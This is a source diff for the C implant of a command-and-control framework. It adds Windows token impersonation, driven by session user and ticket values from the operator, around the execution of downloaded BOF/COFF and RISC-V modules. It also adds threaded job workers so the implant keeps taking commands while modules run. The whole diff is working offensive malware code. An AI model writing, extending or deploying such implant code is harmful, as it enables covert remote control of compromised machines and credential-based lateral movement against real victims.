@@ -56,6 +56,7 @@
 
 #include "cbor.h"
 
+#include <stdatomic.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -592,6 +593,22 @@ static void run_stat(const c2_str_list *cmd, obuf *out) {
   free(cbor);
 }
 
+#if C2_PLATFORM_WINDOWS
+static int module_token_begin(const c2_module_context *ctx, obuf *out) {
+  char err[192] = {0};
+  if (c2_win_token_context_begin(ctx->token, ctx->session_user, ctx->ticket,
+                                 err, sizeof(err)) != 0) {
+    char msg[256];
+    int n = snprintf(msg, sizeof(msg), "token impersonation failed: %s\n",
+                     err[0] != '\0' ? err : "unknown error");
+    if (n > 0)
+      obuf_append(out, msg, (size_t)n);
+    return -1;
+  }
+  return 0;
+}
+#endif
+
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
 /* `!custom_module --mod_name X --type coff --file_to_download Y.gz
  *  --checksum <sha256> --invocation <base64 CBOR>`: the C2's module dispatch.
@@ -657,6 +674,15 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
     return;
   }
 
+  c2_module_context ctx;
+  st = c2_module_context_parse(invocation, strlen(invocation), &ctx);
+  if (st != C2_OK) {
+    obuf_append(out, "custom_module: bad invocation\n", 29);
+    free(obj);
+    free(invocation);
+    return;
+  }
+
   size_t tokbuf_cap = 64u * 1024u;
   char *tokbuf = (char *)malloc(tokbuf_cap);
   if (tokbuf == NULL) {
@@ -707,7 +733,18 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
       return;
     }
     TRACE("[agent] custom_module %s: rv BOF %zu args\n", mod_name, tokenc);
+#if C2_PLATFORM_WINDOWS
+    if (module_token_begin(&ctx, out) != 0) {
+      free(packed);
+      free(tokbuf);
+      free(obj);
+      return;
+    }
+#endif
     execute_rv(s, mem, obj, obj_len, packed, packed_len, dep_checksum, out);
+#if C2_PLATFORM_WINDOWS
+    c2_win_token_context_end();
+#endif
     free(packed);
     free(tokbuf);
     free(obj);
@@ -734,8 +771,18 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
     }
     TRACE("[agent] custom_module %s: %zu args export=%s\n", mod_name, tokenc,
           export_name);
+#if C2_PLATFORM_WINDOWS
+    if (module_token_begin(&ctx, out) != 0) {
+      free(tokbuf);
+      free(obj);
+      return;
+    }
+#endif
     execute_bof(s, mem, obj, obj_len, export_name, tokens, tokenc, dep_checksum,
                 out);
+#if C2_PLATFORM_WINDOWS
+    c2_win_token_context_end();
+#endif
     free(tokbuf);
     free(obj);
     return;
@@ -780,6 +827,112 @@ static void dispatch(const c2_msgtun *m, c2_agent_session *s, c2_memfile *mem,
   } else {
     obuf_append(out, "unsupported command\n", 20);
   }
+}
+
+/* ------------------------------------------------------------------------- */
+/* Job workers */
+/* ------------------------------------------------------------------------- */
+
+typedef struct {
+  c2_agent_session *s;
+  c2_memfile *mem;
+  c2_secureconn *msg;
+  char *job_id;
+  size_t job_id_len;
+  c2_str *words;
+  size_t word_count;
+  c2_str_list cmd_slice;
+} c2_job_ctx;
+
+#define C2_JOB_MAX_ID 4096u
+#define C2_JOB_MAX_WORDS 4096u
+#define C2_JOB_MAX_WORD (1024u * 1024u)
+
+static atomic_flag g_dispatch_lock = ATOMIC_FLAG_INIT;
+static atomic_int g_active_jobs;
+
+static void job_free(c2_job_ctx *job) {
+  if (job == NULL)
+    return;
+  for (size_t i = 0; i < job->word_count; i++)
+    free((void *)job->words[i].ptr);
+  free(job->words);
+  free(job->job_id);
+  free(job);
+}
+
+static c2_job_ctx *job_copy(const c2_msgtun *m, c2_agent_session *s,
+                            c2_memfile *mem, c2_secureconn *msg) {
+  if (m == NULL || s == NULL || mem == NULL || msg == NULL)
+    return NULL;
+  c2_job_ctx *job = (c2_job_ctx *)calloc(1, sizeof(*job));
+  if (job == NULL)
+    return NULL;
+  if (m->job_id.len > C2_JOB_MAX_ID || m->cmd_slice.count > C2_JOB_MAX_WORDS)
+    goto fail;
+  if (m->cmd_slice.count > 0 && m->cmd_slice.items == NULL)
+    goto fail;
+  job->s = s;
+  job->mem = mem;
+  job->msg = msg;
+  job->job_id_len = m->job_id.len;
+  job->job_id = (char *)malloc(m->job_id.len + 1);
+  if (job->job_id == NULL)
+    goto fail;
+  if (m->job_id.len > 0)
+    memcpy(job->job_id, m->job_id.ptr, m->job_id.len);
+  job->job_id[m->job_id.len] = '\0';
+
+  job->word_count = m->cmd_slice.count;
+  if (job->word_count > 0) {
+    job->words = (c2_str *)calloc(job->word_count, sizeof(c2_str));
+    if (job->words == NULL)
+      goto fail;
+    for (size_t i = 0; i < job->word_count; i++) {
+      c2_str w = m->cmd_slice.items[i];
+      if (w.len > C2_JOB_MAX_WORD || (w.len > 0 && w.ptr == NULL))
+        goto fail;
+      char *copy = (char *)malloc(w.len + 1);
+      if (copy == NULL)
+        goto fail;
+      if (w.len > 0)
+        memcpy(copy, w.ptr, w.len);
+      copy[w.len] = '\0';
+      job->words[i] = c2_str_of(copy, w.len);
+    }
+  }
+  job->cmd_slice.items = job->words;
+  job->cmd_slice.count = job->word_count;
+  job->cmd_slice.cap = job->word_count;
+  return job;
+
+fail:
+  job_free(job);
+  return NULL;
+}
+
+static void *job_worker(void *arg) {
+  c2_job_ctx *job = (c2_job_ctx *)arg;
+  if (job == NULL)
+    return NULL;
+  c2_msgtun m;
+  memset(&m, 0, sizeof(m));
+  m.job_id = c2_str_of(job->job_id, job->job_id_len);
+  m.cmd_slice = job->cmd_slice;
+
+  obuf out = {0};
+  while (
+      atomic_flag_test_and_set_explicit(&g_dispatch_lock, memory_order_acquire))
+    ;
+  dispatch(&m, job->s, job->mem, &out);
+  (void)c2_session_send_result(job->s, job->msg, m.job_id, &m.cmd_slice,
+                               (const uint8_t *)out.p, out.len);
+  atomic_flag_clear_explicit(&g_dispatch_lock, memory_order_release);
+
+  free(out.p);
+  job_free(job);
+  atomic_fetch_sub_explicit(&g_active_jobs, 1, memory_order_release);
+  return NULL;
 }
 
 /* ------------------------------------------------------------------------- */
@@ -965,13 +1118,32 @@ static int agent_run(void) {
         continue;
       TRACE("[agent] job received\n");
 
+      /* Run every job on a detached worker: the tunnel keeps reading commands
+       * while a module executes, and one dispatch lock keeps the shared memfs
+       * single-writer. If the platform has no threads, run inline. */
+      c2_job_ctx *job = job_copy(&m, &s, &mem, &msg);
+      if (job != NULL) {
+        atomic_fetch_add_explicit(&g_active_jobs, 1, memory_order_acq_rel);
+        if (c2_platform_thread_start(job_worker, job) == 0)
+          continue;
+        atomic_fetch_sub_explicit(&g_active_jobs, 1, memory_order_release);
+        job_free(job);
+      }
+
       obuf out = {0};
+      while (atomic_flag_test_and_set_explicit(&g_dispatch_lock,
+                                               memory_order_acquire))
+        ;
       dispatch(&m, &s, &mem, &out);
       (void)c2_session_send_result(&s, &msg, m.job_id, &m.cmd_slice,
                                    (const uint8_t *)out.p, out.len);
+      atomic_flag_clear_explicit(&g_dispatch_lock, memory_order_release);
       free(out.p);
     }
 
+    /* Workers send on `msg`; do not close it underneath them. */
+    while (atomic_load_explicit(&g_active_jobs, memory_order_acquire) > 0)
+      c2_platform_sleep_ms(10);
     c2_secureconn_close(&msg);
     unsigned sleep_secs;
     if (tunnel_failed) {
